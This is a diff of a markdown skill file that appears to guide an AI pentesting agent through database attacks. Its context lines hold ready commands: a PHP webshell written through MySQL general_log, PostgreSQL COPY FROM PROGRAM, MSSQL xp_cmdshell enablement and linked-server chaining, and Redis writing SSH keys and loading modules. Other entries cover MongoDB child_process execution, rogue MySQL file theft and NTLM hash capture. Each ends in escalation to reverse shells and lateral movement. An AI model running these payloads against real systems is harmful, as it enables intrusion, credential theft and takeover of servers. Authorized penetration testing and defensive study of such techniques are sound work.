@@ -29,7 +29,6 @@ allowed-tools: Read,Grep,Glob,Bash
 
 ### Rogue MySQL Server Client Attack
 
-
 - **Signal**: Target application connects externally as a MySQL client (or the connection string is controllable)
 - **Hypothesis**: The MySQL client protocol's LOCAL DATA INFILE can be passively exploited by the server to steal client files
 - **Verify**: Start a malicious MySQL server → when the client connects, reply with xFB + target file path → the client automatically sends the file content via LOCAL INFILE → no client-side action needed
@@ -37,7 +36,6 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Sensitive file theft → credential discovery → lateral movement
 
 ### FEDERATED Engine Chained Lateral Movement (A→B→C)
-
 
 - **Signal**: MySQL has the FEDERATED engine and it is accessible
 - **Hypothesis**: The FEDERATED engine can cascade multi-level lateral tables, turning MySQL into an internal network proxy
@@ -47,7 +45,6 @@ allowed-tools: Read,Grep,Glob,Bash
 
 ### general_log Writing Webshell (Non-traditional Path)
 
-
 - **Signal**: MySQL has the FILE privilege but secure_file_priv is empty (INTO OUTFILE is disabled)
 - **Hypothesis**: general_log can write SQL statements into any file, stealthier than INTO OUTFILE
 - **Verify**: `SET global general_log_file='/var/www/html/shell.php'` → `SET global general_log=ON` → `SELECT '<?php system($_GET["c"]);?>'` → general_log writes the SQL statement into the log file → the log file is the Webshell
@@ -55,7 +52,6 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Webshell → server control → internal network lateral movement
 
 ### MySQL UNC Path NTLM Theft
-
 
 - **Signal**: Target MySQL runs on Windows
 - **Hypothesis**: LOAD DATA INFILE/LOAD_FILE triggers UNC path resolution → SMB authentication → NTLMv2 hash leak
@@ -69,7 +65,6 @@ allowed-tools: Read,Grep,Glob,Bash
 
 ### COPY PROGRAM RCE
 
-
 - **Signal**: PostgreSQL 9.3+ superuser
 - **Hypothesis**: COPY FROM PROGRAM can directly execute OS commands and capture the output
 - **Verify**: `CREATE TABLE cmd(cmd_output text); COPY cmd FROM PROGRAM 'id'; SELECT * FROM cmd;` → shell command output written directly into the table
@@ -77,7 +72,6 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: OS command execution → reverse shell → server control
 
 ### PL/PythonU RCE + Large Object UDF
-
 
 - **Signal**: PostgreSQL superuser and the plpythonu extension is available
 - **Hypothesis**: Stored procedure languages can directly execute OS commands. If the extension is unavailable, Large Object + libc UDF is an option
@@ -91,7 +85,6 @@ allowed-tools: Read,Grep,Glob,Bash
 
 ### xp_cmdshell Enable + OLE Automation Alternative
 
-
 - **Signal**: MSSQL has sysadmin or CONTROL SERVER
 - **Hypothesis**: xp_cmdshell is disabled but can be re-enabled, or OLE Automation as an alternative
 - **Verify**: `EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; EXEC xp_cmdshell 'whoami';` → alternative: `sp_OACreate 'WScript.Shell'` OLE Automation → sp_OAMethod executes commands
@@ -100,7 +93,6 @@ allowed-tools: Read,Grep,Glob,Bash
 
 ### Linked Server Multi-level Chained Lateral Movement
 
-
 - **Signal**: MSSQL has a Linked Server configuration
 - **Hypothesis**: Linked Servers can cascade into an A→B→C→Z chain, executing commands hop by hop
 - **Verify**: `SELECT * FROM sys.servers` discovers Linked Servers → OPENQUERY / EXECUTE AT executes on the remote → enable xp_cmdshell at each hop → multi-level chain A→B→C→Z → cross-forest trust exploitation
@@ -108,7 +100,6 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Hop-by-hop penetration → cross-domain/cross-forest access
 
 ### MSSQL Credential Extraction + CLR Assembly RCE
-
 
 - **Signal**: MSSQL dbo privilege or CREATE ASSEMBLY permission
 - **Hypothesis**: CLR assemblies can load .NET code for RCE. Database credentials can be extracted for lateral movement
@@ -121,6 +112,7 @@ allowed-tools: Read,Grep,Glob,Bash
 ## Oracle
 
 ### DBMS_SCHEDULER / Java Stored Procedure RCE
+
 - **Signal**: Oracle DBA or CREATE ANY PROCEDURE privilege
 - **Hypothesis**: DBMS_SCHEDULER can create external jobs to execute OS commands. Java Stored Procedure as fallback
 - **Verify**: `BEGIN DBMS_SCHEDULER.CREATE_JOB(..., job_type=>'EXECUTABLE', ...); END;` → fallback: `CREATE OR REPLACE AND COMPILE JAVA SOURCE NAMED "OSCommand"` → call Runtime.getRuntime().exec()
@@ -128,6 +120,7 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Server control → internal network lateral movement
 
 ### Oracle TNS Poisoning + Cross-database Lateral Movement
+
 - **Signal**: Oracle TNS Listener is accessible
 - **Hypothesis**: The TNS Listener can be poisoned to redirect clients to a malicious database to obtain authentication credentials. DB Link allows lateral movement
 - **Verify**: TNS Listener config poisoning → client connection redirect → capture authentication credentials → if a DB Link exists: `SELECT * FROM table@remote_db` cross-database access
@@ -139,6 +132,7 @@ allowed-tools: Read,Grep,Glob,Bash
 ## NoSQL
 
 ### MongoDB NoSQL Injection + System Command Execution
+
 - **Signal**: MongoDB receives JSON query parameters without strict type filtering
 - **Hypothesis**: $where/$regex/$ne operators can be injected, potentially triggering system command execution
 - **Verify**: `{"$where": "sleep(5000)"}` time-based blind injection → `{"username": {"$ne": ""}}` authentication bypass → if admin obtained: `db.runCommand({eval: "require('child_process').exec('id')"})` or the `$function` operator
@@ -146,6 +140,7 @@ allowed-tools: Read,Grep,Glob,Bash
 - **Escalate**: Database control → data theft → server control (if a shell path is available)
 
 ### Redis Unauthorized → RCE Multiple Paths
+
 - **Signal**: Redis port 6379 accessible without authentication
 - **Hypothesis**: Redis can achieve RCE in multiple ways
 - **Verify**: (1) write SSH public key `config set dir /root/.ssh; config set dbfilename authorized_keys` (2) write a crontab scheduled task (3) write a Webshell into the web directory (4) master-slave replication `SLAVEOF` syncing a malicious module (5) Redis module load `MODULE LOAD /path/to/module.so`
@@ -158,10 +153,10 @@ allowed-tools: Read,Grep,Glob,Bash
 
 > High-tier library skills under this route. Before reading, you MUST first confirm applicability against the current hypothesis; when you need more, grep `library/INDEX.tsv` — do not browse directories one by one. No match → check `library/GAPS.tsv` and propose a new skill; do not force-fit.
 
-- `library/web-exploit/sqli--sql-injection` (elite, 27/30) — Test/exploit SQL injection across MySQL, MSSQL, PostgreSQL, Oracle, SQLite, DB2, BigQuery, Cassandra. Use when params/headers/cookies reach 
+- `library/web-exploit/sqli--sql-injection` (elite, 27/30) — Test/exploit SQL injection across MySQL, MSSQL, PostgreSQL, Oracle, SQLite, DB2, BigQuery, Cassandra. Use when params/headers/cookies reach
 - `library/web-exploit/nosql-injection--nosql-injection` (elite, 26/30) — Test NoSQL injection — operators ($ne, $gt, $regex, $where) + JS into NoSQL DBs. Use on MongoDB, Meteor/DDP, Neo4j, InfluxDB, MEAN/MERN; log
 - `library/methodology/mssql-pentesting--mssql-pentesting` (elite, 25/30) — | MSSQL 数据库服务（1433 端口）渗透测试方法论。涵盖 MSSQL 服务发现、默认凭据测试、数据库枚举、xp_cmdshell 命令执行、链接服务器利用、权限提升、NTLM 哈希窃取、已知漏洞利用。 当 Agent 扫描发现 1433 端口开放、需要测试 MSSQL 认
-- `library/methodology/mysql-pentesting--mysql-pentesting` (elite, 25/30) — | MySQL 数据库服务（3306 端口）渗透测试方法论。涵盖 MySQL 服务发现与版本识别、默认凭据与匿名访问测试、数据库枚举、权限提升（UDF/文件读写/命令执行）、MySQL 注入利用、已知漏洞利用。 当 Agent 扫描发现 3306 端口开放、需要测试 MySQL 
+- `library/methodology/mysql-pentesting--mysql-pentesting` (elite, 25/30) — | MySQL 数据库服务（3306 端口）渗透测试方法论。涵盖 MySQL 服务发现与版本识别、默认凭据与匿名访问测试、数据库枚举、权限提升（UDF/文件读写/命令执行）、MySQL 注入利用、已知漏洞利用。 当 Agent 扫描发现 3306 端口开放、需要测试 MySQL
 - `library/methodology/network-service-pentesting--6379-pentesting-redis` (elite, 25/30) — Pentest Redis instances (port 6379) for enumeration, authentication bypass, data exfiltration, and RCE. Use this skill whenever the user men
 - `library/methodology/postgresql-pentest--pentesting-postgresql` (elite, 24/30) — PostgreSQL database penetration testing and exploitation. Use this skill whenever the user needs to enumerate, exploit, or escalate privileg
 - `library/methodology/sql-database-service-testing--network-databases-sql` (elite, 24/30) — SQL database service pentesting for authorized internal assessments: MSSQL, MySQL, PostgreSQL, Oracle TNS/listener, HSQLDB, and H2. Covers v
